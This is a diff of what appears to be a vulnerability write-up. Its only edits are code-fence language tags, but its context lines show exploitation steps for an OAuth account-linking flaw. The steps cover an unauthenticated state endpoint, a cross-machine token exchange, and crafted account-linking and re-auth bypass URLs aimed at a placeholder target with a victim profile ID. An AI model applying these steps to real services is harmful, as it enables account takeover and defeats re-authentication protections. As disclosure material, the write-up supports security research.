@@ -105,7 +105,7 @@ window.addEventListener('message', (event) => {
 
 ### Cross-Machine Token Exchange
 
-```
+```powershell
 # Step 1: Get fresh OAuth state (unauthenticated)
 GET /api/oauth/state?clientId=APPLICATION_KEY
 → {"data": {"state": "UUID"}, "success": true}
@@ -235,7 +235,7 @@ restricted to owned domains but includes legacy app-hosting namespace (e.g.,
 
 **Exploitation Steps:**
 
-```
+```text
 1. Obtain etoken: https://accountscenter.target.example.com/add/?auth_flow=frl_linking&background_page=%2F
 
 2. Craft auth URL:
@@ -253,13 +253,13 @@ restricted to owned domains but includes legacy app-hosting namespace (e.g.,
 
 Account Linking:
 
-```
+```text
 https://accountscenter.target.example.com/add/?auth_flow=frl_linking&background_page=%2F&blob=BLOB&token=TOKEN
 ```
 
 Re-auth Bypass:
 
-```
+```text
 https://accountscenter.target.example.com/profiles/{VICTIM_PROFILE_ID}/name/?auth_flow=reauth&blob=BLOB&token=TOKEN
 ```
 
